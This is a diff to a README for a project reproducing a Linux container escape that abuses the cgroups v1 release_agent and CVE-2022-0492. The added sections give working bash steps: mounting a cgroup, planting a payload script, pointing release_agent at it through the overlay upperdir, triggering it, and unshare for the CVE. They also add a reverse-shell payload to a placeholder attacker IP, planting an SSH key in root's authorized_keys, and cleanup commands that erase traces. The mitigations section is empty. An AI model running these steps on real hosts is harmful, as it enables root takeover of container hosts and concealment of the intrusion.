@@ -123,7 +123,7 @@ In the attack reproduced in this project, a vulnerable host can be directed to a
 
 ### Capabilities
 
-The last topic required to understand the attack is Linux *capabilities*. Capabilities are a feature of the Linux kernel that enable granular control of administrative privileges on a host, allowing to grant a user only a restricted set of priviledges rather than full root permissions.  Capabilities include the ability to `chown`, `chgroup` files, but also to `mount` filesystems, as well as override access controls.
+The last topic required to understand the attack is Linux *capabilities*. Capabilities are a feature of the Linux kernel that enable granular control of administrative privileges on a host, allowing to grant a user only a restricted set of privileges rather than full root permissions.  Capabilities include the ability to `chown`, `chgroup` files, but also to `mount` filesystems, as well as override access controls.
 
 On POSIX operating systems, any user with `uid=0` and `gid=0` is considered root and thus enjoys root privileges on the host. By recalling that containers are effectively processes isolated by namespaces, whenever the `root` user on a container is mapped to `uid 0, gid 0` outside the container namespace, then the user has actual root capabilities on the host machine. Nevertheless, by restricting the capabilities of a container, the root user within the container can only perform certain privileged actions.
 
@@ -134,24 +134,87 @@ Upon starting a container, the docker daemon allows to control capabilities via 
 ```bash
 docker run --cap-drop=ALL --cap-add=CAP_CHOWN ....
 ```
-Finally, in addition to controlling capabilities, security of applications can be enforced via *security policies*, typically controlled by `seccomp`, `SELinux` or `AppArmor`. For instance, a container could be granted the `CAP_SYS_ADMIN` privilege, but the security policy might prevent the container user from running `mount` to manipulate the mount table. Having covered some of the important building blocks of containers, the next section presents the vulenrability of interest.
+Finally, in addition to controlling capabilities, security of applications can be enforced via *security policies*, typically controlled by `seccomp`, `SELinux` or `AppArmor`. For instance, a container could be granted the `CAP_SYS_ADMIN` privilege, but the security policy might prevent the container user from running `mount` to manipulate the mount table, thus providing and additional layer of security.
+
+Having covered some of the important building blocks of containers, the next section presents the vulenrability of interest.
 
 ## Vulnerability
 
 The attack reproduced in this project abuses the `release_agent` mechanism of CGroups v1 to run arbitrary commands on a vulnerable host. The entrypoint required for the attack is a running container (not necessarily through Docker), whereby the following holds:
 
-- The vulnerable host runs CGroups v1
+- The vulnerable host runs CGroups v1 (or CGroups v1 and v2 in hybrid mode)
 - The attacker has access to the `root` user on the container
 - The root user on the container is mapped to root on the vulnerable host
-- While the container is not required to run in `privileged` mode, the root user on the container must be granded some capabilities, described below.
+- While the container is not required to run in `privileged` mode, the user on the container must be granded some capabilities, described below.
 - Finally, security policies must be disabled
 
-According to the [Linux capabilities man page](https://www.man7.org/linux/man-pages/man7/capabilities.7.html), the following capabilities are required for the abuse of `release_agent` to work:
+According to the [Linux capabilities man page](https://www.man7.org/linux/man-pages/man7/capabilities.7.html), the following capabilities are required in order to mount cgroups and override the `release_agent`:
 
 - CAP_SYS_ADMIN (in order to execute `mount`)
 - CAP_DAC_OVERRIDE (in order to override some access controls)
 
-For unprivileged containers running without `CAP_SYS_ADMIN` capabilities, a [vulnerability](https://nvd.nist.gov/vuln/detail/CVE-2022-0492) in the Linux kernel [up to version 4.15](https://packetstorm.news/files/id/166444) allows to gain the `mount` capability by creating a new namespace with the `mount` permission, if `CAP_DAC_OVERRIDE` is granted.
+### Abusing notify_on_release
+
+A user with `CAP_SYS_ADMIN` capabilities can create a control group and mount a group controller against it. The [proof of concept attack](https://twitter.com/_fel1x/status/1151487051986087936) described by Felix Wihelm exploits the `rdma` controller (alternatively, using the `memory` controller is also suggested).
+```bash
+mkdir /tmp/cgroup
+mount -t cgroup -o rdma cgroup /tmp/cgroup
+ls /tmp/cgroup
+
+cgroup.clone_children  cgroup.procs           cgroup.sane_behavior   docker                 notify_on_release      release_agent          tasks
+```
+If the mount is successful, the cgroup's `release_agent` can be modified to point to a malicious payload installed by the attacker. The payload can be installed in the root overlay's upperdir:
+```bash
+/bin/echo "#! /bin/bash" > /cmd
+/bin/echo "$MALICIOUS_PAYLOAD" >> /cmd
+chmod a+x /cmd
+```
+
+*`/bin/echo` should be preferred to the bash-builtin `echo`, since it returns failure codes*
+
+In order for the payload to be correctly executed by the host, the cgroup's `release_agent` should contain the absolute path to the payload, w.r.t. to the host's root filesystem. This can be easily accomplished by inspecting the container's `/etc/mtab`, and determining the path to the upperdir layer of the container's root overlay:
+```bash
+hostdir="$(sed -n 's/.*\perdir=\([^,]*\).*/\1/p' /etc/mtab)"
+echo "$hostdir/cmd" > /tmp/cgroup/release_agent
+```
+Next, a child cgroup is created, and `notify_on_release` is set to `1`
+```bash
+mkdir /tmp/cgroup/x
+echo "1" > /tmp/cgroup/x/notify_on_release
+```
+Finally, the parent's cgroup release agent is executed upon triggering `notify_on_release` in the child cgroup. This is accomplished by attaching a process to the child's cgroup and make the process exit, leaving the cgroup empty
+```bash
+echo "\$\$" > /tmp/cgroup/x/cgroup.procs
+```
+If all worked out correctly, the host's root should have executed the malicious payload, potentially granting access to the host OS.
+
+### CVE-2022-0492
+
+For unprivileged containers running without `CAP_SYS_ADMIN` capabilities, a [vulnerability](https://nvd.nist.gov/vuln/detail/CVE-2022-0492) in the Linux kernel [up to version 4.15](https://packetstorm.news/files/id/166444) allows to gain the `mount` capability by creating a new namespace with the `mount` permission, if `CAP_DAC_OVERRIDE` is granted to the container. To exploit the vulnerability, a new namespace can be created from the current one:
+```bash
+unshare -UmrC bash
+```
+Upon creating the new namespace, the Linux kernel vulnerability does not check whether the current namespace is granted the `CAP_SYS_ADMIN` capability, thus allowing the user to access the `mount` namespace via `unshare` even when lacking `CAP_SYS_ADMIN`.
+
+### Interesting payloads
+
+Several interesting payloads can be injected in the host system via the `notify_on_release` mechanism. If the attacker has access to a public IP, a reverse shell can be used as payload, by instructing the host container to open a tcp connection toward's the attacker's IP:
+```bash
+MALICIOUS_PAYLOAD='bash -i >& /dev/tcp/X.X.X.X/4321 0>&1'
+```
+The payload starts an interactive bash session, redirecting its standard output and standard error to the `/dev/tcp/X.X.X.X/4321` target. The input file descriptor is redirected to standard output, making sure the three file descriptors are all redirected to the target. Finally, the target is translated by bash to a system call, instructing the host system to open a tcp connection to IP `X.X.X.X` and port `4321`. An attacker running a tcp listener on IP `X.X.X.X` and port '4321' can receive traffic from the compromised host, and obtain root shell access!
+
+If the attacker does not have access to a public IP for running a reverse shell, alternative malicious payloads include attempting to install the attacker's public ssh key to the `/root/.ssh/authorized_keys` file of the compromised host, thus (hopefully) gaining ssh access.
+
+### Cleaning up after the attack
+
+Finally, the last step is cleaning up after the attack is successful
+```bash
+echo "0" > /tmp/cgroup/x/notify_on_release
+echo "" > /tmp/cgroup/release_agent
+rmdir /tmp/cgroup/x
+umount /tmp/cgroup && rmdir /tmp/cgroup
+```
 
 ### Severity
 
@@ -159,6 +222,22 @@ At the time of discolure, CVE-2022-0492 was [assigned a severity of 7.8 (HIGH)](
 
 ## Exploit
 
+For completeness, the full attack steps are reported below, together with a brief enumeration of the target container, in order to ensure that the exploit is viable. Assuming that an attacker has gained access to a container, and that the attacker has obtained a root shell, the first step is determining whether indeed the compromised system is a container.
+// check if root
+
+// check if docker
+
+// check if cgroups1
+
+// check capabilities
+
+// check seccomp status
+
+// run attack!
+
+## Mitigations
+
+---
 
 ## References
 
@@ -174,8 +253,9 @@ At the time of discolure, CVE-2022-0492 was [assigned a severity of 7.8 (HIGH)](
 
 ---
 
+To conclude the document details steps required for setting up a minimal working environment for reproducing the exploit.
+
 ## Installation
 
 ## Running attack
 
-## Mitigations
